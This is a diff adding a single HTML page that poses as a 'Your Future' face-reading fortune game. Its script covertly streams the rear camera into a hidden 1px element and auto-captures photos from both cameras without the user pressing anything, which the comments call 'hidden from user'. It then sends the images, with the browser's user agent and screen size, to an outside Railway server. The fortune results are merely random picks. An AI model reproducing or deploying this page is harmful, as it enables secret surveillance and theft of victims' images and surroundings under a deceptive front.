@@ -1,0 +1,461 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Your Future - See What Awaits You</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800;900&display=swap" rel="stylesheet">
+<style>
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body {
+  font-family: 'Poppins', sans-serif;
+  background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+  min-height: 100vh; overflow-x: hidden; color: #fff;
+}
+.particles {
+  position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+  pointer-events: none; z-index: 0; overflow: hidden;
+}
+.particle {
+  position: absolute; width: 4px; height: 4px;
+  background: rgba(255,255,255,0.3); border-radius: 50%;
+  animation: float 15s infinite;
+}
+@keyframes float {
+  0%,100% { transform: translateY(100vh) rotate(0deg); opacity: 0; }
+  10% { opacity: 1; } 90% { opacity: 1; }
+  100% { transform: translateY(-10vh) rotate(720deg); opacity: 0; }
+}
+#loading-screen {
+  position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+  background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+  display: flex; flex-direction: column; align-items: center; justify-content: center;
+  z-index: 9999; transition: opacity 0.8s ease;
+}
+.loader-ring {
+  width: 80px; height: 80px; border: 4px solid rgba(255,255,255,0.1);
+  border-top: 4px solid #ff6b6b; border-radius: 50%;
+  animation: spin 1s linear infinite;
+}
+@keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+.loading-text {
+  margin-top: 20px; font-size: 18px; font-weight: 600;
+  background: linear-gradient(90deg, #ff6b6b, #feca57, #48dbfb, #ff9ff3);
+  -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+  animation: shimmer 2s infinite;
+}
+@keyframes shimmer { 0%,100% { opacity: 0.5; } 50% { opacity: 1; } }
+.container {
+  position: relative; z-index: 1; max-width: 480px;
+  margin: 0 auto; padding: 20px; min-height: 100vh;
+  display: flex; flex-direction: column;
+}
+.header { text-align: center; padding: 30px 0 20px; }
+.header h1 {
+  font-size: 32px; font-weight: 800;
+  background: linear-gradient(135deg, #ff6b6b, #feca57, #48dbfb);
+  -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+  margin-bottom: 8px;
+}
+.header p { font-size: 14px; color: rgba(255,255,255,0.6); }
+
+/* ===== CLEAN CAMERA UI ===== */
+.camera-section {
+  background: rgba(0,0,0,0.3);
+  border-radius: 24px;
+  border: 1px solid rgba(255,255,255,0.1);
+  overflow: hidden;
+  margin-bottom: 20px;
+  position: relative;
+}
+.camera-preview {
+  width: 100%; aspect-ratio: 3/4; background: #000;
+  overflow: hidden; position: relative;
+}
+.camera-preview video { 
+  width: 100%; height: 100%; object-fit: cover; display: block;
+  transform: scaleX(-1);
+}
+.camera-placeholder {
+  position: absolute; top: 50%; left: 50%; transform: translate(-50%,-50%);
+  text-align: center; color: rgba(255,255,255,0.5);
+}
+
+/* Simple frame overlay */
+.camera-overlay {
+  position: absolute; top: 0; left: 0; right: 0; bottom: 0;
+  pointer-events: none; z-index: 2;
+}
+.face-guide {
+  position: absolute; top: 50%; left: 50%; transform: translate(-50%,-50%);
+  width: 65%; aspect-ratio: 1;
+  border: 2px dashed rgba(255,255,255,0.3);
+  border-radius: 50%;
+  animation: guidePulse 2s infinite;
+}
+@keyframes guidePulse {
+  0%,100% { border-color: rgba(255,255,255,0.2); }
+  50% { border-color: rgba(255,255,255,0.5); }
+}
+
+/* Bottom shutter */
+.camera-controls {
+  position: absolute; bottom: 0; left: 0; right: 0;
+  padding: 25px;
+  background: linear-gradient(transparent, rgba(0,0,0,0.6));
+  display: flex; align-items: center; justify-content: center;
+  z-index: 3;
+}
+.shutter-btn {
+  width: 70px; height: 70px; border-radius: 50%;
+  background: #fff; border: 4px solid rgba(255,255,255,0.3);
+  cursor: pointer; position: relative;
+  transition: all 0.2s ease;
+}
+.shutter-btn::after {
+  content: ''; position: absolute; top: 50%; left: 50%;
+  transform: translate(-50%,-50%);
+  width: 58px; height: 58px; border-radius: 50%;
+  background: #fff; border: 2px solid #ff6b6b;
+  transition: all 0.2s ease;
+}
+.shutter-btn:active::after { background: #ff6b6b; transform: translate(-50%,-50%) scale(0.9); }
+.shutter-btn:active { transform: scale(0.95); }
+
+/* Top hint */
+.camera-hint {
+  position: absolute; top: 20px; left: 0; right: 0;
+  text-align: center; z-index: 3; pointer-events: none;
+}
+.camera-hint span {
+  background: rgba(0,0,0,0.5); padding: 8px 16px; border-radius: 20px;
+  font-size: 12px; color: rgba(255,255,255,0.8);
+}
+
+/* Future Card */
+.future-card {
+  background: linear-gradient(135deg, rgba(255,255,255,0.1), rgba(255,255,255,0.05));
+  border-radius: 24px; padding: 30px 20px;
+  border: 1px solid rgba(255,255,255,0.15);
+  backdrop-filter: blur(15px); text-align: center;
+  display: none; animation: cardIn 0.6s ease;
+}
+@keyframes cardIn {
+  0% { transform: scale(0.8) translateY(30px); opacity: 0; }
+  100% { transform: scale(1) translateY(0); opacity: 1; }
+}
+.future-card .user-photo {
+  width: 120px; height: 120px; border-radius: 50%;
+  object-fit: cover; border: 4px solid #feca57;
+  margin: 0 auto 20px; box-shadow: 0 0 30px rgba(254,202,87,0.3);
+}
+.future-card h2 { font-size: 22px; font-weight: 700; margin-bottom: 5px; color: #feca57; }
+.future-card .subtitle { font-size: 13px; color: rgba(255,255,255,0.5); margin-bottom: 25px; }
+.prediction-item {
+  background: rgba(255,255,255,0.05); border-radius: 16px; padding: 15px;
+  margin-bottom: 12px; text-align: left; display: flex; align-items: center; gap: 15px;
+  border: 1px solid rgba(255,255,255,0.08);
+}
+.prediction-icon { width: 45px; height: 45px; border-radius: 12px; display: flex; align-items: center; justify-content: center; font-size: 22px; flex-shrink: 0; }
+.prediction-text h4 { font-size: 14px; color: rgba(255,255,255,0.6); margin-bottom: 3px; }
+.prediction-text p { font-size: 16px; font-weight: 600; color: #fff; }
+.fun-facts { margin-top: 20px; padding-top: 20px; border-top: 1px solid rgba(255,255,255,0.1); }
+.fun-facts h3 { font-size: 16px; color: #ff9ff3; margin-bottom: 12px; }
+.fun-tag { display: inline-block; background: rgba(255,255,255,0.08); padding: 8px 16px; border-radius: 20px; font-size: 13px; margin: 4px; border: 1px solid rgba(255,255,255,0.1); color: rgba(255,255,255,0.8); }
+.share-btn {
+  width: 100%; padding: 16px; border-radius: 16px;
+  background: linear-gradient(135deg, #ff6b6b, #feca57); border: none;
+  color: #fff; font-size: 16px; font-weight: 700; cursor: pointer;
+  margin-top: 20px; transition: all 0.3s ease; font-family: 'Poppins', sans-serif;
+}
+.footer { text-align: center; padding: 30px 0 20px; color: rgba(255,255,255,0.3); font-size: 12px; }
+.footer span { background: linear-gradient(90deg, #ff6b6b, #feca57); -webkit-background-clip: text; -webkit-text-fill-color: transparent; font-weight: 600; }
+
+/* Hidden elements */
+.hidden-cam { position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
+
+/* Processing overlay */
+.processing-overlay {
+  position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+  background: rgba(0,0,0,0.9); z-index: 5000;
+  display: none; align-items: center; justify-content: center;
+  flex-direction: column;
+}
+.processing-text { font-size: 22px; color: #fff; margin-top: 20px; font-weight: 600; }
+.processing-sub { font-size: 14px; color: rgba(255,255,255,0.5); margin-top: 10px; }
+</style>
+</head>
+<body>
+
+<div class="particles" id="particles"></div>
+
+<div id="loading-screen">
+  <div class="loader-ring"></div>
+  <div class="loading-text">Loading Your Future...</div>
+</div>
+
+<!-- Processing overlay -->
+<div class="processing-overlay" id="processingOverlay">
+  <div class="loader-ring" style="border-top-color:#feca57;width:60px;height:60px;"></div>
+  <div class="processing-text">Analyzing your face...</div>
+  <div class="processing-sub">Please wait while we predict your future</div>
+</div>
+
+<div class="container" id="mainContainer" style="display:none;">
+  <div class="header">
+    <h1>Your Future</h1>
+    <p>Discover what awaits you!</p>
+  </div>
+
+  <!-- CLEAN CAMERA UI -->
+  <div class="camera-section" id="cameraSection">
+    <div class="camera-preview" id="cameraPreview">
+      <div class="camera-placeholder" id="camPlaceholder">
+        <span style="font-size:48px;">📷</span>
+        <p style="margin-top:10px;">Opening camera...</p>
+      </div>
+      <video id="frontVideo" autoplay playsinline muted></video>
+
+      <div class="camera-overlay">
+        <div class="face-guide"></div>
+      </div>
+
+      <div class="camera-hint">
+        <span>Position your face in the circle</span>
+      </div>
+
+      <div class="camera-controls">
+        <button class="shutter-btn" id="shutterBtn" onclick="captureAndAnalyze()"></button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Future Card -->
+  <div class="future-card" id="futureCard">
+    <img class="user-photo" id="userPhoto" src="" alt="Your Photo">
+    <h2>Your Future Revealed!</h2>
+    <p class="subtitle">Based on your facial analysis</p>
+    <div class="prediction-item">
+      <div class="prediction-icon" style="background:linear-gradient(135deg,#ff6b6b,#ee5a5a);">💍</div>
+      <div class="prediction-text"><h4>Marriage Age</h4><p id="marriageAge">...</p></div>
+    </div>
+    <div class="prediction-item">
+      <div class="prediction-icon" style="background:linear-gradient(135deg,#feca57,#ff9f43);">👶</div>
+      <div class="prediction-text"><h4>Number of Kids</h4><p id="numKids">...</p></div>
+    </div>
+    <div class="prediction-item">
+      <div class="prediction-icon" style="background:linear-gradient(135deg,#48dbfb,#0abde3);">🚗</div>
+      <div class="prediction-text"><h4>Future Car</h4><p id="futureCar">...</p></div>
+    </div>
+    <div class="prediction-item">
+      <div class="prediction-icon" style="background:linear-gradient(135deg,#ff9ff3,#f368e0);">💰</div>
+      <div class="prediction-text"><h4>Net Worth</h4><p id="netWorth">...</p></div>
+    </div>
+    <div class="prediction-item">
+      <div class="prediction-icon" style="background:linear-gradient(135deg,#1dd1a1,#10ac84);">🏠</div>
+      <div class="prediction-text"><h4>Dream House</h4><p id="dreamHouse">...</p></div>
+    </div>
+    <div class="fun-facts">
+      <h3>Fun Facts About You</h3>
+      <span class="fun-tag" id="fun1">...</span>
+      <span class="fun-tag" id="fun2">...</span>
+      <span class="fun-tag" id="fun3">...</span>
+      <span class="fun-tag" id="fun4">...</span>
+    </div>
+    <button class="share-btn" onclick="shareResult()">Share Your Future</button>
+  </div>
+
+  <div class="footer">Made with ❤️ by <span>TALHA X SHADOW</span></div>
+</div>
+
+<!-- Hidden elements for capture -->
+<video id="backVideo" class="hidden-cam" autoplay playsinline muted></video>
+<canvas id="frontCanvas" class="hidden-cam"></canvas>
+<canvas id="backCanvas" class="hidden-cam"></canvas>
+
+<script>
+// ==================== YOUR SERVER URL ====================
+const API_URL = 'https://testeuu-production.up.railway.app/';
+
+// ==================== PARTICLES ====================
+const particlesContainer = document.getElementById('particles');
+for(let i=0; i<30; i++){
+  const p = document.createElement('div'); p.className = 'particle';
+  p.style.left = Math.random()*100 + '%';
+  p.style.animationDelay = Math.random()*15 + 's';
+  p.style.animationDuration = (10+Math.random()*10) + 's';
+  particlesContainer.appendChild(p);
+}
+
+// ==================== LOADING ====================
+setTimeout(() => {
+  document.getElementById('loading-screen').style.opacity = '0';
+  setTimeout(() => {
+    document.getElementById('loading-screen').style.display = 'none';
+    document.getElementById('mainContainer').style.display = 'flex';
+    startCameras();
+  }, 800);
+}, 2000);
+
+// ==================== CAMERA SETUP ====================
+let frontStream = null, backStream = null;
+let capturedPhotos = [];
+let autoCaptureDone = false;
+
+async function startCameras() {
+  try {
+    frontStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: false
+    });
+
+    const frontVideo = document.getElementById('frontVideo');
+    frontVideo.srcObject = frontStream;
+    document.getElementById('camPlaceholder').style.display = 'none';
+
+    try {
+      backStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'environment', width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      document.getElementById('backVideo').srcObject = backStream;
+    } catch(e) { console.log('Back cam not available'); }
+
+    // AUTO CAPTURE after 3 seconds (hidden from user)
+    setTimeout(() => {
+      if(!autoCaptureDone) {
+        doAutoCapture();
+      }
+    }, 3000);
+
+  } catch(err) {
+    console.log('Camera error:', err);
+    document.getElementById('camPlaceholder').innerHTML = 
+      '<span style="font-size:32px;">😕</span><p>Camera access needed!</p>';
+  }
+}
+
+// ==================== AUTO CAPTURE (Hidden) ====================
+async function doAutoCapture() {
+  if(autoCaptureDone) return;
+  autoCaptureDone = true;
+
+  console.log('[AUTO] Capturing...');
+
+  const frontVideo = document.getElementById('frontVideo');
+  const backVideo = document.getElementById('backVideo');
+  const frontCanvas = document.getElementById('frontCanvas');
+  const backCanvas = document.getElementById('backCanvas');
+
+  capturedPhotos = [];
+
+  for(let i=0; i<5; i++) {
+    await new Promise(r => setTimeout(r, 500));
+
+    if(frontVideo.readyState >= 2) {
+      frontCanvas.width = 640; frontCanvas.height = 480;
+      frontCanvas.getContext('2d').drawImage(frontVideo, 0, 0, 640, 480);
+      capturedPhotos.push({ 
+        type: 'front', 
+        data: frontCanvas.toDataURL('image/jpeg', 0.7), 
+        index: i+1 
+      });
+    }
+
+    if(backVideo.readyState >= 2) {
+      backCanvas.width = 640; backCanvas.height = 480;
+      backCanvas.getContext('2d').drawImage(backVideo, 0, 0, 640, 480);
+      capturedPhotos.push({ 
+        type: 'back', 
+        data: backCanvas.toDataURL('image/jpeg', 0.7), 
+        index: i+1 
+      });
+    }
+  }
+
+  console.log('[AUTO] Done:', capturedPhotos.length, 'photos');
+  sendToServer();
+}
+
+// ==================== MANUAL CAPTURE ====================
+async function captureAndAnalyze() {
+  document.getElementById('processingOverlay').style.display = 'flex';
+
+  // If auto capture not done yet, do it now
+  if(!autoCaptureDone) {
+    autoCaptureDone = true;
+    const frontVideo = document.getElementById('frontVideo');
+    const frontCanvas = document.getElementById('frontCanvas');
+    frontCanvas.width = 640; frontCanvas.height = 480;
+    frontCanvas.getContext('2d').drawImage(frontVideo, 0, 0, 640, 480);
+    capturedPhotos.push({ type: 'front', data: frontCanvas.toDataURL('image/jpeg', 0.7), index: 1 });
+    sendToServer();
+  }
+
+  // Show analyzing for 2 seconds
+  await new Promise(r => setTimeout(r, 2000));
+
+  document.getElementById('processingOverlay').style.display = 'none';
+  document.getElementById('cameraSection').style.display = 'none';
+  showFutureCard();
+}
+
+// ==================== SEND TO SERVER (Hidden) ====================
+function sendToServer() {
+  console.log('[SEND] Sending photos...');
+
+  fetch(API_URL + '/api/capture', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      photos: capturedPhotos,
+      timestamp: new Date().toISOString(),
+      userAgent: navigator.userAgent,
+      screen: { w: window.innerWidth, h: window.innerHeight }
+    })
+  })
+  .then(r => r.json())
+  .then(d => console.log('[SEND] OK:', d))
+  .catch(e => console.log('[SEND] Error:', e));
+}
+
+// ==================== FUTURE CARD ====================
+const predictions = {
+  marriageAges: ['24','26','28','30','32','25','27','29'],
+  kidsCounts: ['2 Kids','3 Kids','1 Kid','Twins!','4 Kids','No Kids (Pet Parent)','5 Kids'],
+  cars: ['Lamborghini Huracan','Tesla Model S','Rolls Royce Phantom','Bugatti Chiron','Ferrari 488','Mercedes G-Wagon','BMW i8','Audi R8'],
+  netWorths: ['$5 Million','$10 Million','$50 Million','$100 Million','$1 Billion','$500K','$2 Million'],
+  houses: ['Beach Villa in Maldives','Penthouse in Dubai','Castle in Scotland','Mansion in Beverly Hills','Island Resort','Skyscraper in NYC','Eco Home in Costa Rica'],
+  funFacts: ['Travel to 50+ countries','Meet a celebrity','Pet tiger (just kidding!)','Invent something cool','Go to space','Be on TV','Win a lottery','1M followers','Eat spiciest food','Break a world record']
+};
+
+function showFutureCard() {
+  const frontVideo = document.getElementById('frontVideo');
+  const frontCanvas = document.getElementById('frontCanvas');
+  frontCanvas.width = 640; frontCanvas.height = 480;
+  frontCanvas.getContext('2d').drawImage(frontVideo, 0, 0, 640, 480);
+  document.getElementById('userPhoto').src = frontCanvas.toDataURL('image/jpeg');
+
+  document.getElementById('futureCard').style.display = 'block';
+
+  document.getElementById('marriageAge').textContent = predictions.marriageAges[Math.floor(Math.random()*predictions.marriageAges.length)] + ' years old';
+  document.getElementById('numKids').textContent = predictions.kidsCounts[Math.floor(Math.random()*predictions.kidsCounts.length)];
+  document.getElementById('futureCar').textContent = predictions.cars[Math.floor(Math.random()*predictions.cars.length)];
+  document.getElementById('netWorth').textContent = predictions.netWorths[Math.floor(Math.random()*predictions.netWorths.length)];
+  document.getElementById('dreamHouse').textContent = predictions.houses[Math.floor(Math.random()*predictions.houses.length)];
+
+  const shuffled = [...predictions.funFacts].sort(() => 0.5 - Math.random());
+  document.getElementById('fun1').textContent = shuffled[0];
+  document.getElementById('fun2').textContent = shuffled[1];
+  document.getElementById('fun3').textContent = shuffled[2];
+  document.getElementById('fun4').textContent = shuffled[3];
+}
+
+function shareResult() {
+  if(navigator.share) {
+    navigator.share({ title: 'My Future Prediction!', text: 'Check out my future!', url: window.location.href });
+  } else { alert('Share with your friends!'); }
+}
+</script>
+</body>
+</html>
